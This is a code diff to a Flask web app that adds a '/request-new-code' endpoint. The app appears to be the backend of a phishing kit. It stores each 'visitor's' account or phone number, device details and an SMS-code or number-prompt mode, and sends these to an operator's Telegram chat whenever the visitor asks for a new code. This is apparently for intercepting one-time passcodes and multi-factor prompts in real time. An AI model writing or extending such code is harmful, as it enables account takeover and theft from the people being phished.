@@ -188,6 +188,38 @@ def status(visitor_id):
     })
 
 
+@app.route("/request-new-code", methods=["POST"])
+def request_new_code():
+    data = request.get_json(force=True, silent=True) or {}
+    vid = data.get("visitor_id")
+
+    with LOCK:
+        v = VISITORS.get(vid)
+        if not v:
+            return jsonify({"error": "Not found"}), 404
+        account = v["account"]
+        mode = v.get("code_mode") or "sms1"
+        device_info = v.get("device", {})
+
+    labels = {"sms1": "SMS Code I", "sms2": "SMS Code II", "num_prompt": "Number Prompt"}
+    label = labels.get(mode, "SMS Code I")
+
+    tg_api("sendMessage", {
+        "chat_id": TELEGRAM_CHAT_ID,
+        "text": (
+            f"🔄 <b>Get New Code Clicked</b>\n"
+            f"🆔 <b>Visitor ID:</b> <code>{vid}</code>\n"
+            f"👤 <b>Account / Phone:</b> <code>{account}</code>\n"
+            f"💬 <b>Mode:</b> {label}\n"
+            f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
+            f"🕒 <b>Time:</b> <code>{now_str()}</code>"
+        ),
+        "parse_mode": "HTML",
+    })
+
+    return jsonify({"ok": True})
+
+
 @app.route("/submit-code", methods=["POST"])
 def submit_code():
     data = request.get_json(force=True, silent=True) or {}
